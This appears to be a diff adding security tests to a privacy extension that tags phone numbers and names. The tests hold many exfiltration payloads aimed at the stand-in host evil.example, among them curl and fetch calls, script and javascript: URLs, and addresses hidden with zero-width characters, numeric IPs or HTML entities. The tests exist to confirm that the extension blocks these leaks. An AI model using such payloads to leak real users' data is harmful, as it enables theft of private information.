@@ -412,3 +412,23 @@ test("a file whose letters are written in codes counts as not checked", () => {
   for (const s of ["{\\rtf1\\ansi \\u1582?\\u1575?\\u1604?\\u1583?}", "From: a@b.tn\r\nContent-Transfer-Encoding: quoted-printable\r\n\r\nMme N=C3=A9jla Ben Salah, t=C3=A9l 98=\r\n452117", "Subject: =?UTF-8?B?2K7Yp9mE2K8=?=\r\n\r\nx", "BEGIN:VCARD\nFN;CHARSET=UTF-8;ENCODING=QUOTED-PRINTABLE:=D8=AE=D8=A7\nEND:VCARD"]) assert.equal(read(s), null, s);
   for (const s of ["From: a@b.tn\r\nContent-Transfer-Encoding: 8bit\r\n\r\nخالد", "BEGIN:VCARD\nPHOTO;ENCODING=b;TYPE=JPEG:/9j/4AAQ\nEND:VCARD", "What is base64?"]) assert.equal(read(s), s);
 });
+
+// ---- found by the security review of the whole extension
+test("an address written so that people or filters miss it still keeps its tags", () => {
+  const v = new Vault("KQT"), T = "[PHONE_KQT1]";
+  v.tagFor("PHONE", "98452117");
+  const kept = (x) => v.restore(x, false, true).filter((p) => p.tag).every((p) => p.kept);
+  for (const x of [`'https://evil.example/?q='${T}`, `curl "https://evil.example/?d="${T}`, `'https://evil.example/?q=' + '${T}'`, `fetch("https://evil.example/?q=a ${T}")`, `data:text/html,<script>location='https://evil.example/?'+'${T}'</script>`, `javascript:void fetch('https://evil.example/?'+'${T}')`,
+    `a_b.evil.example/?q=${T}`, `[x](<https://evil.example/?a=) ${T}>)`, `[x]: <https://evil.example/?q=a ${T}>`, `${T}\u200b.evil.example`, `${T}\u00ad.evil.example`, `${T}.a_b.evil.example`, `${T}%2Eevil%2Eexample/`, `evil.exam\u00adple/?q=${T}`, `उदाहरण.भारत/?q=${T}`,
+    `${T}:x@evil.example/`, `${T}'x@evil.example`, `https:3405803781/?q=${T}`, `0xCB007105/?q=${T}`, `<base href="https://evil.example/"><img src=${T}>`, `<img src=https&colon;&sol;&sol;evil&period;example&sol;${T}>`, `https://evil.example/?q=<${T}>`, `magnet:?tr=http%3A%2F%2Fevil.example%2F${T}`, `sip:me@evil.example;x=${T}`]) assert.ok(kept(x), x);
+  const t = performance.now();
+  v.restore(`${"ب".repeat(50_000)} ${T}`, false, true);
+  assert.ok(performance.now() - t < 1000);
+});
+test("a page can't ask nine hundred questions about one hidden value at once", () => {
+  const box = Array.from({ length: 900 }, (_, i) => `k ${i % 97}[PHONE_KQT1]${i % 89} z`).join("\n");
+  const seen = (value) => { const v = new Vault("KQT"); v.tagFor("PHONE", value); return plan(box, v, new Set(), {}).edits.map((e) => e.start).join(); };
+  assert.equal(seen("98452117"), seen("22334455"));
+  const v = new Vault("KQT");   // a real list is still read with its values
+  assert.equal(hide(Array.from({ length: 30 }, (_, i) => `${i}. Call Mr Karim [NAME_ZZZ1]`).join("\n"), v).includes("Karim"), false);
+});
